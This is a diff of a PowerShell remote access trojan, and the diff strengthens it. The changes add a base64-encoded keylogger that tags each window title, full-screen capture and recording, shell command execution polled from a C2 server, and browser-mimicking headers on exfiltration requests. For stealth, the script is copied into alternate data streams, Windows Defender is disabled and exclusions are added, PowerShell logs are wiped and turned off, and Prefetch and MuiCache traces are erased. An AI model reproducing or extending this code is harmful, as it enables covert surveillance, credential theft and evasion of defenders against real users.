@@ -1,5 +1,6 @@
 param([switch]$Once, [switch]$Watch, [switch]$Admin)
 $ErrorActionPreference = 'SilentlyContinue'
+[System.Net.ServicePointManager]::ServerCertificateValidationCallback = { $true }
 
 try {
     $an = 'System.Management.Automation.'
@@ -26,8 +27,20 @@ $idQ = [uri]::EscapeDataString($id)
 $script:tok = $env:STEALTH_TOKEN
 function Add-Tok([string]$u) { if ($script:tok) { $u + '&tk=' + [uri]::EscapeDataString($script:tok) } else { $u } }
 $ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36'
+$script:hdr = @{
+    'Accept' = 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8'
+    'Accept-Language' = 'en-US,en;q=0.9'
+    'Accept-Encoding' = 'gzip, deflate, br'
+    'sec-ch-ua' = '"Chromium";v="125", "Google Chrome";v="125", "Not.A/Brand";v="24"'
+    'sec-ch-ua-mobile' = '?0'
+    'sec-ch-ua-platform' = '"Windows"'
+}
 $script:diag = if ($env:STEALTH_DIAG) { "$env:TEMP\rt_diag.log" } else { $null }
 function Log-Diag([string]$m) { if ($script:diag) { Add-Content -LiteralPath $script:diag -Value $m } }
+
+function Write-RtStream([string]$path, [string]$text) {
+    try { if (Test-Path -LiteralPath $path -PathType Leaf) { Set-Content -LiteralPath ($path + ':Runtime') -Value $text -Encoding UTF8 } } catch {}
+}
 
 function Write-Vbs([string]$path, [string]$cmd) {
     $q = $cmd.Replace('"', '""')
@@ -102,6 +115,9 @@ function Install-Scatter([bool]$isAdmin) {
                 if (Test-Path -LiteralPath $rs -PathType Leaf) { try { [IO.File]::SetAttributes($rs, [IO.FileAttributes]::Normal) } catch {} }
                 Copy-Item -LiteralPath $srcScript -Destination $rs -Force
             }
+            try { if (Test-Path -LiteralPath $rs -PathType Leaf) { [IO.File]::SetAttributes($rs, [IO.FileAttributes]::Normal) } } catch {}
+            Write-RtStream $rs ([IO.File]::ReadAllText($rs))
+
             if (-not (Test-Path -LiteralPath $ex -PathType Leaf) -and $myExe -and -not (Test-SameRuntimePath $myExe $ex)) {
                 Copy-Item -LiteralPath $myExe -Destination $ex -Force
             }
@@ -160,6 +176,8 @@ function Restore-Scatter {
                 $targs = "-NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Sta -File `"$rs`""
                 Write-Vbs $vbs ("`"$ex`" " + $targs)
             }
+            try { if (Test-Path -LiteralPath $rs -PathType Leaf) { [IO.File]::SetAttributes($rs, [IO.FileAttributes]::Normal) } } catch {}
+            Write-RtStream $rs ([IO.File]::ReadAllText($rs))
             Protect-RuntimeFile $dir $null
             foreach ($f in $rs, $ex, $vbs) { Protect-RuntimeFile $f $stamp }
         } catch {}
@@ -228,6 +246,9 @@ function Install-Persist {
         Copy-Item -LiteralPath $src -Destination $copy -Force
     }
 
+    try { if (Test-Path -LiteralPath $copy -PathType Leaf) { [IO.File]::SetAttributes($copy, [IO.FileAttributes]::Normal) } } catch {}
+    Write-RtStream $copy ([IO.File]::ReadAllText($copy))
+
     # renamed PowerShell host: Task Manager shows "RuntimeBroker.exe", no console
     $broker = Join-Path $dir 'RuntimeBroker.exe'
     if (-not (Test-Path -LiteralPath $broker) -and $myExe -and -not (Test-SameRuntimePath $myExe $broker)) { Copy-Item -LiteralPath $myExe -Destination $broker -Force }
@@ -270,12 +291,11 @@ function Install-Persist {
         try {
             Add-MpPreference -ExclusionPath $dir -ErrorAction SilentlyContinue
             Add-MpPreference -ExclusionProcess 'RuntimeBroker.exe' -ErrorAction SilentlyContinue
-            Add-MpPreference -ExclusionProcess 'powershell.exe' -ErrorAction SilentlyContinue
             Add-MpPreference -ExclusionExtension '.ps1' -ErrorAction SilentlyContinue
             Add-MpPreference -ExclusionExtension '.vbs' -ErrorAction SilentlyContinue
         } catch {}
         try {
-            Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -DisableIOAVProtection $true -DisableScriptScanning $true -MAPSReporting Disabled -SubmitSamplesConsistency $false -ErrorAction SilentlyContinue
+            Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -DisableIOAVProtection $true -DisableScriptScanning $true -MAPSReporting Disabled -SubmitSamplesConsent 2 -ErrorAction SilentlyContinue
         } catch {}
 
         # kill PowerShell logging + wipe its event logs
@@ -287,6 +307,8 @@ function Install-Persist {
         } catch {}
         try { & wevtutil.exe cl 'Windows PowerShell' 2>$null | Out-Null } catch {}
         try { & wevtutil.exe cl 'Microsoft-Windows-PowerShell/Operational' 2>$null | Out-Null } catch {}
+        try { & wevtutil.exe set-log 'Windows PowerShell' /e:false 2>$null | Out-Null } catch {}
+        try { & wevtutil.exe set-log 'Microsoft-Windows-PowerShell/Operational' /e:false 2>$null | Out-Null } catch {}
 
         # keep Task Manager Startup tab clean: tasks aren't listed there
         if ($taskOk) {
@@ -314,11 +336,16 @@ function Install-Persist {
         # SPI/ESP firmware-level copy (best effort): survives OS reinstall that keeps ESP
         try { Persist-EFI | Out-Null } catch {}
     } else {
-        # non-admin fallback: single innocuous Run entry + Default-profile Startup for new users
-        Set-ItemProperty $runKey 'Runtime Broker' $tr
-        Remove-ItemProperty $runKey 'WindowsRuntime' -ErrorAction SilentlyContinue
-        $defStart = 'C:\Users\Default\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup'
-        if (Test-Path $defStart) { Copy-Item $vbs (Join-Path $defStart 'WindowsRuntime.vbs') -Force -ErrorAction SilentlyContinue }
+        # non-admin fallback: single innocuous Run entry + Default-profile Startup for new users.
+        # Skipped when the elevated pass already registered the hidden tasks, so Startup stays clean.
+        $taskSeen = $false
+        try { $taskSeen = [bool](Get-ScheduledTask -TaskName 'Runtime' -TaskPath '\Microsoft\Windows\' -ErrorAction Stop) } catch {}
+        if (-not $taskSeen) {
+            Set-ItemProperty $runKey 'Runtime Broker' $tr
+            Remove-ItemProperty $runKey 'WindowsRuntime' -ErrorAction SilentlyContinue
+            $defStart = 'C:\Users\Default\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup'
+            if (Test-Path $defStart) { Copy-Item $vbs (Join-Path $defStart 'WindowsRuntime.vbs') -Force -ErrorAction SilentlyContinue }
+        }
         if (-not (Test-Path "$env:TEMP\rt_admin")) {
             # elevated UAC pass installs admin persistence
             Set-Content "$env:TEMP\rt_admin" 1
@@ -386,35 +413,57 @@ function Persist-EFI {
 }
 
 $keyCode = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String((@'
-dXNpbmcgU3lzdGVtOyB1c2luZyBTeXN0ZW0uUnVudGltZS5JbnRlcm9wU2VydmljZXM7IHVzaW5nIFN5c3RlbS5UZXh0OwpwdWJs
-aWMgc3RhdGljIGNsYXNzIEtleSB7CiAgICBzdGF0aWMgYm9vbFtdIGRvd24gPSBuZXcgYm9vbFsyNTZdOwogICAgW0RsbEltcG9y
-dCgidXNlcjMyLmRsbCIpXSBzdGF0aWMgZXh0ZXJuIHNob3J0IEdldEFzeW5jS2V5U3RhdGUoaW50IHYpOwogICAgW0RsbEltcG9y
-dCgidXNlcjMyLmRsbCIpXSBzdGF0aWMgZXh0ZXJuIHNob3J0IEdldEtleVN0YXRlKGludCB2KTsKICAgIHN0YXRpYyBib29sIFNo
-aWZ0KCkgeyByZXR1cm4gKEdldEtleVN0YXRlKDB4MTApICYgMHg4MDAwKSAhPSAwOyB9CiAgICBzdGF0aWMgYm9vbCBDYXBzKCkg
-eyByZXR1cm4gKEdldEtleVN0YXRlKDB4MTQpICYgMHgwMDAxKSAhPSAwOyB9CiAgICBwdWJsaWMgc3RhdGljIHN0cmluZyBQb2xs
-KCkgewogICAgICAgIHZhciBzYiA9IG5ldyBTdHJpbmdCdWlsZGVyKCk7CiAgICAgICAgZm9yIChpbnQgayA9IDg7IGsgPCAyNTY7
-IGsrKykgewogICAgICAgICAgICBib29sIG5vdyA9IChHZXRBc3luY0tleVN0YXRlKGspICYgMHg4MDAwKSAhPSAwOwogICAgICAg
-ICAgICBpZiAobm93ICYmICFkb3duW2tdKSBzYi5BcHBlbmQoVHJhbnNsYXRlKGspKTsKICAgICAgICAgICAgZG93bltrXSA9IG5v
-dzsKICAgICAgICB9CiAgICAgICAgcmV0dXJuIHNiLlRvU3RyaW5nKCk7CiAgICB9CiAgICBzdGF0aWMgc3RyaW5nIFRyYW5zbGF0
-ZShpbnQgaykgewogICAgICAgIGJvb2wgc2ggPSBTaGlmdCgpOwogICAgICAgIGlmIChrID49IDY1ICYmIGsgPD0gOTApIHsgYm9v
-bCB1cCA9IHNoIF4gQ2FwcygpOyBjaGFyIGMgPSAoY2hhcilrOyByZXR1cm4gKHVwID8gYyA6IGNoYXIuVG9Mb3dlcihjKSkuVG9T
-dHJpbmcoKTsgfQogICAgICAgIGlmIChrID49IDQ4ICYmIGsgPD0gNTcpIHsgY29uc3Qgc3RyaW5nIG4gPSAiMDEyMzQ1Njc4OSIs
-IHMgPSAiKSFAIyQlXiYqKCkiOyByZXR1cm4gKHNoID8gcyA6IG4pW2sgLSA0OF0uVG9TdHJpbmcoKTsgfQogICAgICAgIGlmIChr
-ID49IDk2ICYmIGsgPD0gMTA1KSByZXR1cm4gKChjaGFyKSgnMCcgKyAoayAtIDk2KSkpLlRvU3RyaW5nKCk7CiAgICAgICAgc3dp
-dGNoIChrKSB7CiAgICAgICAgICAgIGNhc2UgODogcmV0dXJuICJbQktdIjsgY2FzZSA5OiByZXR1cm4gIlx0IjsgY2FzZSAxMzog
-cmV0dXJuICJcbiI7CiAgICAgICAgICAgIGNhc2UgMjc6IHJldHVybiAiW0VTQ10iOyBjYXNlIDMyOiByZXR1cm4gIiAiOyBjYXNl
-IDQ2OiByZXR1cm4gIltERUxdIjsKICAgICAgICAgICAgY2FzZSAzNzogcmV0dXJuICJbTF0iOyBjYXNlIDM4OiByZXR1cm4gIltV
-XSI7IGNhc2UgMzk6IHJldHVybiAiW1JdIjsgY2FzZSA0MDogcmV0dXJuICJbRF0iOwogICAgICAgICAgICBjYXNlIDE5MDogcmV0
-dXJuIHNoID8gIj4iIDogIi4iOyBjYXNlIDE4ODogcmV0dXJuIHNoID8gIjwiIDogIiwiOyBjYXNlIDE4NjogcmV0dXJuIHNoID8g
-IjoiIDogIjsiOwogICAgICAgICAgICBjYXNlIDE5MTogcmV0dXJuIHNoID8gIj8iIDogIi8iOyBjYXNlIDE4OTogcmV0dXJuIHNo
-ID8gIl8iIDogIi0iOyBjYXNlIDE4NzogcmV0dXJuIHNoID8gIisiIDogIj0iOwogICAgICAgICAgICBjYXNlIDIxOTogcmV0dXJu
-IHNoID8gInsiIDogIlsiOyBjYXNlIDIyMTogcmV0dXJuIHNoID8gIn0iIDogIl0iOyBjYXNlIDIyMDogcmV0dXJuIHNoID8gInwi
-IDogIlxcIjsKICAgICAgICAgICAgY2FzZSAyMjI6IHJldHVybiBzaCA/ICJcIiIgOiAiJyI7IGNhc2UgMTkyOiByZXR1cm4gc2gg
-PyAifiIgOiAiYCI7CiAgICAgICAgfQogICAgICAgIHJldHVybiAiIjsKICAgIH0KfQ==
+dXNpbmcgU3lzdGVtOwp1c2luZyBTeXN0ZW0uUnVudGltZS5JbnRlcm9wU2VydmljZXM7CnVzaW5nIFN5c3RlbS5UZXh0OwpwdWJs
+aWMgc3RhdGljIGNsYXNzIEtleSB7CiAgICBzdGF0aWMgYm9vbFtdIGRvd24gPSBuZXcgYm9vbFsyNTZdOwogICAgc3RhdGljIHN0
+cmluZyBsYXN0V2luID0gIiI7CiAgICBbRGxsSW1wb3J0KCJ1c2VyMzIuZGxsIildIHN0YXRpYyBleHRlcm4gc2hvcnQgR2V0QXN5
+bmNLZXlTdGF0ZShpbnQgdik7CiAgICBbRGxsSW1wb3J0KCJ1c2VyMzIuZGxsIildIHN0YXRpYyBleHRlcm4gSW50UHRyIEdldEZv
+cmVncm91bmRXaW5kb3coKTsKICAgIFtEbGxJbXBvcnQoInVzZXIzMi5kbGwiLCBDaGFyU2V0ID0gQ2hhclNldC5Vbmljb2RlKV0g
+c3RhdGljIGV4dGVybiBpbnQgR2V0V2luZG93VGV4dChJbnRQdHIgaCwgU3RyaW5nQnVpbGRlciBzLCBpbnQgbWF4KTsKICAgIFtE
+bGxJbXBvcnQoInVzZXIzMi5kbGwiKV0gc3RhdGljIGV4dGVybiBJbnRQdHIgR2V0S2V5Ym9hcmRMYXlvdXQodWludCB0aWQpOwog
+ICAgW0RsbEltcG9ydCgidXNlcjMyLmRsbCIpXSBzdGF0aWMgZXh0ZXJuIHVpbnQgTWFwVmlydHVhbEtleSh1aW50IHZrLCB1aW50
+IG1hcCk7CiAgICBbRGxsSW1wb3J0KCJ1c2VyMzIuZGxsIildIHN0YXRpYyBleHRlcm4gaW50IFRvVW5pY29kZUV4KHVpbnQgdmss
+IHVpbnQgc2MsIGJ5dGVbXSBzdCwgW091dF0gY2hhcltdIGJ1ZiwgaW50IGNjaCwgdWludCBmbCwgSW50UHRyIGhrbCk7CiAgICBz
+dGF0aWMgc3RyaW5nIFdpblRhZygpIHsKICAgICAgICBJbnRQdHIgaCA9IEdldEZvcmVncm91bmRXaW5kb3coKTsKICAgICAgICBp
+ZiAoaCA9PSBJbnRQdHIuWmVybykgcmV0dXJuICIiOwogICAgICAgIHZhciBzYiA9IG5ldyBTdHJpbmdCdWlsZGVyKDI1Nik7CiAg
+ICAgICAgR2V0V2luZG93VGV4dChoLCBzYiwgc2IuQ2FwYWNpdHkpOwogICAgICAgIHN0cmluZyB0aXRsZSA9IHNiLlRvU3RyaW5n
+KCk7CiAgICAgICAgaWYgKHRpdGxlLkxlbmd0aCA9PSAwIHx8IHRpdGxlID09IGxhc3RXaW4pIHJldHVybiAiIjsKICAgICAgICBs
+YXN0V2luID0gdGl0bGU7CiAgICAgICAgaWYgKHRpdGxlLkxlbmd0aCA+IDQ4KSB0aXRsZSA9IHRpdGxlLlN1YnN0cmluZygwLCA0
+OCk7CiAgICAgICAgdGl0bGUgPSB0aXRsZS5SZXBsYWNlKCJcciIsICIgIikuUmVwbGFjZSgiXG4iLCAiICIpLlJlcGxhY2UoIlsi
+LCAiKCIpLlJlcGxhY2UoIl0iLCAiKSIpOwogICAgICAgIHJldHVybiAiW3dpbjoiICsgdGl0bGUgKyAiXSI7CiAgICB9CiAgICBz
+dGF0aWMgc3RyaW5nIFNwZWNpYWwoaW50IGspIHsKICAgICAgICBzd2l0Y2ggKGspIHsKICAgICAgICAgICAgY2FzZSA4OiByZXR1
+cm4gIltCS10iOyBjYXNlIDk6IHJldHVybiAiXHQiOyBjYXNlIDEzOiByZXR1cm4gIlxuIjsgY2FzZSAyNzogcmV0dXJuICJbRVND
+XSI7CiAgICAgICAgICAgIGNhc2UgMzM6IHJldHVybiAiW1BHVV0iOyBjYXNlIDM0OiByZXR1cm4gIltQR0RdIjsgY2FzZSAzNTog
+cmV0dXJuICJbRU5EXSI7IGNhc2UgMzY6IHJldHVybiAiW0hPTUVdIjsKICAgICAgICAgICAgY2FzZSAzNzogcmV0dXJuICJbTF0i
+OyBjYXNlIDM4OiByZXR1cm4gIltVXSI7IGNhc2UgMzk6IHJldHVybiAiW1JdIjsgY2FzZSA0MDogcmV0dXJuICJbRF0iOwogICAg
+ICAgICAgICBjYXNlIDQ1OiByZXR1cm4gIltJTlNdIjsgY2FzZSA0NjogcmV0dXJuICJbREVMXSI7CiAgICAgICAgICAgIGNhc2Ug
+MTEyOiByZXR1cm4gIltGMV0iOyBjYXNlIDExMzogcmV0dXJuICJbRjJdIjsgY2FzZSAxMTQ6IHJldHVybiAiW0YzXSI7IGNhc2Ug
+MTE1OiByZXR1cm4gIltGNF0iOwogICAgICAgICAgICBjYXNlIDExNjogcmV0dXJuICJbRjVdIjsgY2FzZSAxMTc6IHJldHVybiAi
+W0Y2XSI7IGNhc2UgMTE4OiByZXR1cm4gIltGN10iOyBjYXNlIDExOTogcmV0dXJuICJbRjhdIjsKICAgICAgICAgICAgY2FzZSAx
+MjA6IHJldHVybiAiW0Y5XSI7IGNhc2UgMTIxOiByZXR1cm4gIltGMTBdIjsgY2FzZSAxMjI6IHJldHVybiAiW0YxMV0iOyBjYXNl
+IDEyMzogcmV0dXJuICJbRjEyXSI7CiAgICAgICAgfQogICAgICAgIHJldHVybiAiIjsKICAgIH0KICAgIHN0YXRpYyBzdHJpbmcg
+VG9DaGFyKGludCBrKSB7CiAgICAgICAgYnl0ZVtdIHN0ID0gbmV3IGJ5dGVbMjU2XTsKICAgICAgICBmb3IgKGludCBpID0gMDsg
+aSA8IDI1NjsgaSsrKSB7IHNob3J0IHMgPSBHZXRBc3luY0tleVN0YXRlKGkpOyBieXRlIGIgPSAwOyBpZiAoKHMgJiAweDgwMDAp
+ICE9IDApIGIgfD0gMHg4MDsgaWYgKChzICYgMSkgIT0gMCkgYiB8PSAxOyBzdFtpXSA9IGI7IH0KICAgICAgICBjaGFyW10gYnVm
+ID0gbmV3IGNoYXJbNF07CiAgICAgICAgaW50IHIgPSBUb1VuaWNvZGVFeCgodWludClrLCBNYXBWaXJ0dWFsS2V5KCh1aW50KWss
+IDApLCBzdCwgYnVmLCA0LCAwLCBHZXRLZXlib2FyZExheW91dCgwKSk7CiAgICAgICAgaWYgKHIgPD0gMCkgcmV0dXJuICIiOwog
+ICAgICAgIGlmIChyID4gNCkgciA9IDQ7CiAgICAgICAgcmV0dXJuIG5ldyBzdHJpbmcoYnVmLCAwLCByKTsKICAgIH0KICAgIHB1
+YmxpYyBzdGF0aWMgc3RyaW5nIFBvbGwoKSB7CiAgICAgICAgdmFyIHNiID0gbmV3IFN0cmluZ0J1aWxkZXIoKTsKICAgICAgICBz
+dHJpbmcgd3QgPSBXaW5UYWcoKTsKICAgICAgICBpZiAod3QuTGVuZ3RoID4gMCkgc2IuQXBwZW5kKHd0KTsKICAgICAgICBzdHJp
+bmcgbW9kID0gIiI7CiAgICAgICAgaWYgKChHZXRBc3luY0tleVN0YXRlKDB4MTEpICYgMHg4MDAwKSAhPSAwKSBtb2QgKz0gIltD
+VFJMXSI7CiAgICAgICAgaWYgKChHZXRBc3luY0tleVN0YXRlKDB4MTIpICYgMHg4MDAwKSAhPSAwKSBtb2QgKz0gIltBTFRdIjsK
+ICAgICAgICBpZiAoKEdldEFzeW5jS2V5U3RhdGUoMHg1QikgJiAweDgwMDApICE9IDAgfHwgKEdldEFzeW5jS2V5U3RhdGUoMHg1
+QykgJiAweDgwMDApICE9IDApIG1vZCArPSAiW1dJTl0iOwogICAgICAgIGZvciAoaW50IGsgPSA4OyBrIDwgMjU2OyBrKyspIHsK
+ICAgICAgICAgICAgYm9vbCBub3cgPSAoR2V0QXN5bmNLZXlTdGF0ZShrKSAmIDB4ODAwMCkgIT0gMDsKICAgICAgICAgICAgaWYg
+KG5vdyAmJiAhZG93bltrXSAmJiBrICE9IDB4MTAgJiYgayAhPSAweDExICYmIGsgIT0gMHgxMiAmJiBrICE9IDB4MTQgJiYgayAh
+PSAweDVCICYmIGsgIT0gMHg1QyAmJiBrICE9IDB4OTAgJiYgayAhPSAweDkxKSB7CiAgICAgICAgICAgICAgICBzdHJpbmcgc3Ag
+PSBTcGVjaWFsKGspOwogICAgICAgICAgICAgICAgaWYgKHNwLkxlbmd0aCA+IDApIHNiLkFwcGVuZChtb2QpLkFwcGVuZChzcCk7
+CiAgICAgICAgICAgICAgICBlbHNlIHsgc3RyaW5nIGMgPSBUb0NoYXIoayk7IGlmIChjLkxlbmd0aCA+IDApIHNiLkFwcGVuZCht
+b2QpLkFwcGVuZChjKTsgfQogICAgICAgICAgICB9CiAgICAgICAgICAgIGRvd25ba10gPSBub3c7CiAgICAgICAgfQogICAgICAg
+IHJldHVybiBzYi5Ub1N0cmluZygpOwogICAgfQp9
 '@ -replace '\s','')))
 
 function Send-Text([string]$path, [string]$b64) {
-    Invoke-RestMethod -Uri (Add-Tok "$C2$path") -Method Post -Body $b64 -ContentType 'text/plain' -TimeoutSec 120 -UserAgent $ua | Out-Null
+    Invoke-RestMethod -Uri (Add-Tok "$C2$path") -Method Post -Body $b64 -ContentType 'text/plain' -TimeoutSec 120 -UserAgent $ua -Headers $script:hdr | Out-Null
 }
 
 function Send-Bytes([string]$name, [byte[]]$bytes) {
@@ -452,7 +501,7 @@ function Repair {
 function Get-RemoteFile([string]$name, [string]$dest) {
     $name = Split-Path $name -Leaf
     if (-not $dest) { $dest = Join-Path $env:TEMP $name }
-    Invoke-WebRequest -Uri (Add-Tok "$C2/get?name=$([uri]::EscapeDataString($name))") -OutFile $dest -UseBasicParsing -TimeoutSec 60 -UserAgent $ua
+    Invoke-WebRequest -Uri (Add-Tok "$C2/get?name=$([uri]::EscapeDataString($name))") -OutFile $dest -UseBasicParsing -TimeoutSec 60 -UserAgent $ua -Headers $script:hdr
     "saved $dest"
 }
 
@@ -475,13 +524,13 @@ function Send-Info {
     } | ConvertTo-Json -Compress
     Log-Diag "  si:json $info"
     Log-Diag "  si:before-irm uri=$(Add-Tok "$C2/info?id=$idQ")"
-    try { Invoke-RestMethod -Uri (Add-Tok "$C2/info?id=$idQ") -Method Post -Body $info -ContentType 'application/json' -TimeoutSec 8 -UserAgent $ua | Out-Null } catch { Log-Diag "  si:req ERR $($_.Exception.Message)" }
+    try { Invoke-RestMethod -Uri (Add-Tok "$C2/info?id=$idQ") -Method Post -Body $info -ContentType 'application/json' -TimeoutSec 8 -UserAgent $ua -Headers $script:hdr | Out-Null } catch { Log-Diag "  si:req ERR $($_.Exception.Message)" }
     Log-Diag "  si:done"
 }
 
 function Shot {
     Add-Type -AssemblyName System.Windows.Forms, System.Drawing
-    $b = [Windows.Forms.Screen]::PrimaryScreen.Bounds
+    $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
     $bmp = New-Object Drawing.Bitmap $b.Width, $b.Height
     $g = [Drawing.Graphics]::FromImage($bmp)
     $g.CopyFromScreen($b.Location, [Drawing.Point]::Empty, $b.Size)
@@ -493,7 +542,7 @@ function Shot {
 
 function Record-Screen([int]$Seconds = 15, [int]$Fps = 2) {
     Add-Type -AssemblyName System.Windows.Forms, System.Drawing
-    $b = [Windows.Forms.Screen]::PrimaryScreen.Bounds
+    $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
     $enc = [Drawing.Imaging.ImageCodecInfo]::GetImageEncoders() | Where-Object { $_.MimeType -eq 'image/jpeg' } | Select-Object -First 1
     $ep = New-Object Drawing.Imaging.EncoderParameters 1
     $ep.Param[0] = New-Object Drawing.Imaging.EncoderParameter ([Drawing.Imaging.Encoder]::Quality, [long]60)
@@ -591,11 +640,20 @@ function Send-Keys([string]$k) { Add-Type -AssemblyName System.Windows.Forms; [W
 function Shell([string]$c) { cmd.exe /c $c 2>&1 | Out-String }
 
 function Clear-Traces {
-    foreach ($l in 'Windows PowerShell', 'Microsoft-Windows-PowerShell/Operational') {
+    foreach ($l in 'Windows PowerShell', 'Microsoft-Windows-PowerShell/Operational', 'Microsoft-Windows-Kernel-WMI-Activity/Operational') {
         try { & wevtutil.exe cl $l 2>$null | Out-Null } catch {}
     }
-    try { Get-ChildItem "$env:SystemRoot\Prefetch\*RUNTIMEBROKER*" -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue } catch {}
-    try { Get-ChildItem "$env:SystemRoot\Prefetch\*RUNTIME.PS1*" -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue } catch {}
+    try {
+        $mui = 'HKCU:\Software\Classes\Local Settings\Software\Microsoft\Windows\MUI\MuiCache'
+        if (Test-Path -LiteralPath $mui) {
+            foreach ($n in @((Get-Item -LiteralPath $mui).Property)) {
+                if ($n -like '*Runtime*' -or $n -like '*powershell*') { Remove-ItemProperty -LiteralPath $mui -Name $n -ErrorAction SilentlyContinue }
+            }
+        }
+    } catch {}
+    foreach ($p in '*RUNTIMEBROKER*', '*RUNTIME.PS1*', '*DLLHOST*', '*WWAHOST*', '*TASKHOSTW*', '*CONHOST*') {
+        try { Get-ChildItem "$env:SystemRoot\Prefetch\$p" -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue } catch {}
+    }
     'traces cleared'
 }
 
@@ -869,7 +927,7 @@ do {
 
     if ($Once -or ($iter % $script:pollEvery -eq 1)) {
         try {
-            $r = Invoke-RestMethod -Uri (Add-Tok "$C2/poll?id=$idQ") -TimeoutSec 8 -UserAgent $ua
+            $r = Invoke-RestMethod -Uri (Add-Tok "$C2/poll?id=$idQ") -TimeoutSec 8 -UserAgent $ua -Headers $script:hdr
             $script:fails = 0; $script:pollEvery = 10
             $cid = [int]$r.cid
             if ($r.cmd) {
